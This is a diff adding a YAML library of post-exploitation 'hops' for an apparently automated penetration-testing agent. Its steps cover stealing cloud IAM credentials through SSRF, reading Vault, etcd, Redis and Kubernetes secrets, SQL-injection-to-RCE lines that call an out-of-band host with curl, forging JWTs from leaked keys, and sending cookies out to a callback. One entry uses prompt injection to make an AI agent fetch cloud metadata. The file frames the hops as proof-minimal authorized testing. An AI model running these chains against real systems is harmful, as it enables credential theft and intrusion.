@@ -1,0 +1,233 @@
+# Hop library (METIS_MASTER_PLAN §3.1).
+#
+# One entry per thing an operator does with a foothold: what it produces,
+# what it requires, the request that does it, and the oracle that proves it.
+# None of these is a vulnerability class and no skill owns them — they are
+# exactly where failed chains stop (Redis, Vault, Jenkins, etcd, object
+# storage, container registries, cloud metadata, Kubernetes, CI).
+#
+# Hops are proof-minimal by design (§3.5): read one key, fetch one metadata
+# path, prove one command — never enumerate, dump or keep customer data.
+# ``cost_profile: write`` hops change state beyond the agent's own test
+# objects and are proposed, not executed, unless approved.
+
+hops:
+  cloud_metadata_imds:
+    produces: [cloud:metadata]
+    requires: [net:ssrf:internal]
+    do: >-
+      Fetch http://169.254.169.254/latest/meta-data/ through the SSRF sink
+      (try IMDSv1 first; for IMDSv2 send the token header via the sink if it
+      reflects request headers).
+    oracle: Response contains ami-id, instance-id or the meta-data/ directory listing.
+    cost_profile: read
+    service: true
+  imds_iam_role_token:
+    produces: [cloud:iam:temp]
+    requires: [cloud:metadata]
+    do: >-
+      Fetch /latest/meta-data/iam/security-credentials/ then the role name
+      through the same sink.
+    oracle: JSON with AccessKeyId, SecretAccessKey and Token fields.
+    cost_profile: read
+    service: true
+  vault_token_via_cloud_auth:
+    produces: [auth:vault]
+    requires: [cloud:iam:temp, net:reach:vault]
+    do: >-
+      Authenticate to Vault with the cloud IAM credential (login endpoint
+      aws/gcp/azure) and read back a client_token.
+    oracle: JSON auth.client_token returned.
+    cost_profile: read
+    service: true
+  vault_kv_read:
+    produces: [vault:read]
+    requires: [auth:vault, net:reach:vault]
+    do: >-
+      GET /v1/<mount>/data/<path> with the Vault token header — directly or
+      carried through a header-forwarding SSRF.
+    oracle: JSON response has a .data.data object.
+    cost_profile: read
+    service: true
+  redis_raw_socket_read:
+    produces: [data:redis:read]
+    requires: [exec:rce, net:reach:redis]
+    do: >-
+      Open a raw socket to the cache and send RESP inline commands
+      (CRLF-terminated): SELECT 0, then GET on one key the application owns.
+    oracle: A bulk-string ($) reply for the key value.
+    cost_profile: read
+    service: true
+  etcd_keys_read:
+    produces: [k8s:secret:read]
+    requires: [net:reach:etcd]
+    do: >-
+      GET /v2/keys/?recursive=true (etcd v2) or a v3 /v3/kv/range POST for one
+      key prefix.
+    oracle: JSON with a k8s secret value or base64 certificate material.
+    cost_profile: read
+    service: true
+  k8s_secret_read_via_api:
+    produces: [k8s:secret:read]
+    requires: [auth:k8s, net:reach:k8s]
+    do: >-
+      GET /api/v1/namespaces/<ns>/secrets with the service-account or stolen
+      bearer token.
+    oracle: SecretList JSON with at least one item.
+    cost_profile: read
+    service: true
+  pod_exec_read_secrets:
+    produces: [k8s:secret:read]
+    requires: [pod:exec]
+    do: >-
+      Exec one command in a pod: cat the service-account token and one secret
+      mount under /var/run/secrets.
+    oracle: A JWT/secret file contents returned.
+    cost_profile: read
+    service: true
+  jenkins_script_console:
+    produces: [exec:command]
+    requires: [auth:jenkins, net:reach:jenkins]
+    do: >-
+      POST /scriptText with a Groovy snippet printing a unique marker.
+    oracle: The marker echoed in the response body.
+    cost_profile: write
+    service: true
+  registry_push_build_step:
+    produces: [exec:rce]
+    requires: [registry:push, ci:pipeline:write]
+    do: >-
+      Push an image whose build/run step writes a unique marker file, then
+      trigger one pipeline run.
+    oracle: The marker appears in the running workload or its logs.
+    cost_profile: write
+    service: true
+  object_storage_read:
+    produces: [data:object_storage:read]
+    requires: [net:reach:object_storage]
+    do: >-
+      List one bucket and GET one object (proof-minimal) with discovered
+      credentials or an unauthenticated endpoint.
+    oracle: A listing/object body returned.
+    cost_profile: read
+    service: true
+  db_write_via_sqli:
+    produces: [data:db:write]
+    requires: [data:db:read]
+    do: >-
+      Confirm stacked queries or an UPDATE/INSERT path on the injectable
+      parameter (one benign write to our own test row).
+    oracle: Our test row changes.
+    cost_profile: write
+  sqli_postgres_rce:
+    produces: [exec:rce]
+    requires: [data:db:write]
+    do: >-
+      COPY ... TO PROGRAM 'curl http://<oob>/<marker>' as superuser, or an
+      equivalent command-execution extension.
+    oracle: OOB callback carrying the marker, or command output in-band.
+    cost_profile: write
+  sqli_mssql_rce:
+    produces: [exec:rce]
+    requires: [data:db:write]
+    do: >-
+      Enable xp_cmdshell and run one command printing a unique marker.
+    oracle: Marker in command output or OOB callback.
+    cost_profile: write
+  lfi_read_signing_keys:
+    produces: [cred:secret:signing]
+    requires: [file:read]
+    do: >-
+      Read /proc/self/environ, .env, settings.py, appsettings.json or the
+      framework's secret file through the read primitive.
+    oracle: A SECRET/KEY/TOKEN assignment pattern in the recovered file.
+    cost_profile: read
+  forge_jwt_from_secret:
+    produces: [auth:forge:jwt]
+    requires: [cred:secret:signing]
+    do: >-
+      Sign a token with the recovered secret (matching the server's alg) and
+      submit it to one privileged endpoint.
+    oracle: Privileged data returned for the forged token.
+    cost_profile: read
+  forge_session_from_secret:
+    produces: [auth:forge:session]
+    requires: [cred:secret:signing]
+    do: >-
+      Sign a framework session cookie (Flask itsdangerous, Rails RAILS_SECRET,
+      Express JWT cookie) and request an admin page.
+    oracle: Admin page or privileged API response.
+    cost_profile: read
+  pivot_rce_to_internal_reach:
+    produces: [net:reach:internal]
+    requires: [exec:rce]
+    do: >-
+      From the RCE shell, curl one internal address returned by the cloud
+      metadata or service discovery.
+    oracle: Any internal service response.
+    cost_profile: read
+  redis_unauth_reach:
+    produces: [data:redis:read]
+    requires: [net:reach:redis]
+    do: >-
+      Send RESP inline commands over the raw port (no auth): SELECT 0, GET on
+      one application-owned key.
+    oracle: Bulk-string reply or -ERR authentication reply proving reach.
+    cost_profile: read
+    service: true
+  etcd_unauth_reach:
+    produces: [k8s:secret:read]
+    requires: [net:reach:etcd]
+    do: GET /version then /v2/keys/?recursive=true without credentials.
+    oracle: Version JSON and a keys listing.
+    cost_profile: read
+    service: true
+  smuggling_reach_internal:
+    produces: [net:reach:internal]
+    requires: [net:smuggling]
+    do: >-
+      Smuggle one request to an internal-only route prefix past the front-end.
+    oracle: An internal-only response the front-end would have blocked.
+    cost_profile: read
+  host_header_control_to_reset_link:
+    produces: [net:link_hijack]
+    requires: [net:host_header_control]
+    do: >-
+      Request a password reset for our own test account with the poisoned
+      host; read the link host from our mailbox.
+    oracle: Reset link points at the attacker-controlled host.
+    cost_profile: read
+  stored_xss_admin_bot:
+    produces: [browser:js_exec:admin]
+    requires: [browser:js_exec:stored]
+    do: >-
+      Store the payload where an elevated actor renders it (admin queue,
+      support view, log viewer, notification preview) and wait for the OOB
+      callback from that context.
+    oracle: OOB callback carrying admin-context evidence (URL, DOM, cookies).
+    cost_profile: read
+  cookie_theft_via_xss:
+    produces: [cred:token:user]
+    requires: [browser:js_exec]
+    do: >-
+      Execute the payload in a victim-context browser (admin bot, our second
+      principal) and exfiltrate document.cookie / localStorage to OOB.
+    oracle: Session token received on the callback route.
+    cost_profile: read
+  prompt_injection_to_ssrf:
+    produces: [net:ssrf:internal]
+    requires: [ai:prompt_injection]
+    do: >-
+      Inject an instruction making the agent fetch
+      http://169.254.169.254/latest/meta-data/ with its own tool permissions.
+    oracle: Metadata content surfaces in the agent's output.
+    cost_profile: read
+  ssti_to_rce:
+    produces: [exec:rce]
+    requires: [ssti:eval]
+    do: >-
+      Engine escape ladder after arithmetic confirms evaluation
+      ({{7*7}} → Jinja/Twig, ${7*7} → FreeMarker/SpEL): run the per-engine
+      command payload printing a unique marker.
+    oracle: Marker in response or OOB callback.
+    cost_profile: write
